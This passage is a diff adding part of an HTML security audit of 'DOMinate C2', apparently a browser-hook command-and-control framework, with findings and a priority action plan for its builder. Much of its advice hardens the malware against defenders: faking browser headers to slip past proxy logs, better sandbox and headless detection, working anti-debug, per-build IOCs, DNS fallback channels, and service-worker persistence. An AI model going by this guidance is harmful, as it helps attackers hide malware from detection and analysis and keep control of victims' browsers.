+          <span class="badge badge--low">Low</span>
+          <span class="finding-title">SW usa mesmo cache name para scripts e persistence</span>
+          <span class="finding-file">hook/src/persistence/service_worker.js:25-26</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>SW e persistence usam <code>app-static-v1</code>. Acoplamento desnecess&aacute;rio entre caches n&atilde;o relacionados.</p>
+          <h4>Fix</h4>
+          <p>Cache name &uacute;nico e randomizado por fun&ccedil;&atilde;o.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--low">Low</span>
+          <span class="finding-title">XHR poll Accept header anom&acirc;lo</span>
+          <span class="finding-file">hook/src/comms/xhr_poll.js:103-106</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>GET com s&oacute; <code>Accept: application/json</code> se destaca em proxy logs. Browser real envia <code>text/html,application/xhtml+xml,...</code>.</p>
+          <h4>Fix</h4>
+          <p>Mimetizar headers de browser real. Adicionar <code>Accept-Language</code> e <code>Referer</code> fake.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--low">Low</span>
+          <span class="finding-title">WS URL parsing com indexOf('/ws') d&aacute; falso positivo</span>
+          <span class="finding-file">hook/src/hook.js:77-81</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p><code>wsUrl.indexOf('/ws') === -1</code> encontra <code>/ws</code> dentro de <code>/news/</code> &mdash; n&atilde;o appenda <code>/ws</code> quando deveria. URL <code>https://c2.example.com/news/</code> conecta no endpoint errado.</p>
+          <h4>Fix</h4>
+          <p>Usar <code>!wsUrl.endsWith('/ws')</code> ou construir URL a partir de componentes parsed.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--low">Low</span>
+          <span class="finding-title">headless detection incompleta (Puppeteer stealth passa)</span>
+          <span class="finding-file">hook/src/evasion/anti_sandbox.js:72-97</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Chrome headless moderno com <code>--disable-blink-features=AutomationControlled</code> + Puppeteer stealth plugin passa todos os checks atuais.</p>
+          <h4>Fix</h4>
+          <p>Checks adicionais: <code>window.chrome && !window.chrome.app</code>, <code>navigator.connection.rtt === 0</code>, stack trace analysis.</p>
+        </div>
+      </div>
+
+    </div>
+  </div>
+
+  <!-- ============================================================ -->
+  <!-- PRIORITY ACTION ITEMS -->
+  <!-- ============================================================ -->
+  <div class="actions">
+    <h2>&gt; Plano de A&ccedil;&atilde;o Priorit&aacute;rio para o Construtor</h2>
+    <ol>
+      <li><strong>CRITICAL &mdash; Path traversal (3 inst&acirc;ncias):</strong> server/api/modules.py, server/api/hooklets.py, hooklet_engine/builder.py &mdash; canonicalizar todos os paths com <code>Path.resolve().is_relative_to()</code></li>
+      <li><strong>CRITICAL &mdash; Auth bypass prefix-matching:</strong> server/main.py <code>_PUBLIC_PATHS</code> &mdash; mudar para match exato ou set</li>
+      <li><strong>CRITICAL &mdash; Session hijacking:</strong> server/core/session_manager.py &mdash; adicionar <code>resume_token</code> criptogr&aacute;fico</li>
+      <li><strong>CRITICAL &mdash; Key exchange plaintext:</strong> hook/src/comms/* &mdash; implementar ECDH ou enforcar TLS (WSS)</li>
+      <li><strong>CRITICAL &mdash; Code injection no SW:</strong> hook/src/persistence/service_worker.js &mdash; <code>JSON.stringify(hookUrl)</code></li>
+      <li><strong>CRITICAL &mdash; Push notif sem E2E:</strong> hook/src/persistence/push_notif.js &mdash; encriptar payloads com session key</li>
+      <li><strong>CRITICAL &mdash; JWT na URL do WS:</strong> panel/src/ws/realtime.js &mdash; mover JWT para primeiro frame WS</li>
+      <li><strong>CRITICAL &mdash; WS sem valida&ccedil;&atilde;o:</strong> panel/src/ws/realtime.js &mdash; validar schema + singleton WS</li>
+      <li><strong>HIGH &mdash; Session key em respostas API:</strong> server/api/sessions.py &mdash; filtrar campos sens&iacute;veis</li>
+      <li><strong>HIGH &mdash; CORS wildcard:</strong> server/main.py &mdash; restringir origens</li>
+      <li><strong>HIGH &mdash; SECRET_KEY vol&aacute;til:</strong> server/config.py &mdash; persistir chave</li>
+      <li><strong>HIGH &mdash; Anti-debug no-op:</strong> hook/src/hook.js &mdash; wiring real dos callbacks</li>
+      <li><strong>HIGH &mdash; Channel exposto em _$h:</strong> hook/src/hook.js &mdash; closure scope</li>
+      <li><strong>HIGH &mdash; IOCs hardcoded:</strong> hook/* &mdash; gerar per-build</li>
+      <li><strong>HIGH &mdash; M&oacute;dulos sem sandbox:</strong> hook/src/runner.js &mdash; iframe sandboxed</li>
+      <li><strong>HIGH &mdash; Sem fallback de canal:</strong> hook/src/hook.js + compiler.js &mdash; negocia&ccedil;&atilde;o WS&rarr;SSE&rarr;XHR&rarr;DNS</li>
+    </ol>
+  </div>
+
+  <div style="margin-top:2rem;padding:1rem 0;border-top:1px solid var(--border);font-size:0.75rem;color:var(--text-muted);font-family:var(--mono);">
+    DOMinate C2 Security Audit &mdash; 2026-08-13 &mdash; Auditor Session &mdash; 144 arquivos / 5 subsistemas / 156 findings
+  </div>
+
+</div>
+
+<script>
+function toggleSection(header) {
+  header.parentElement.classList.toggle('collapsed');
+}
+function toggleFinding(el) {
+  el.classList.toggle('expanded');
+}
+</script>
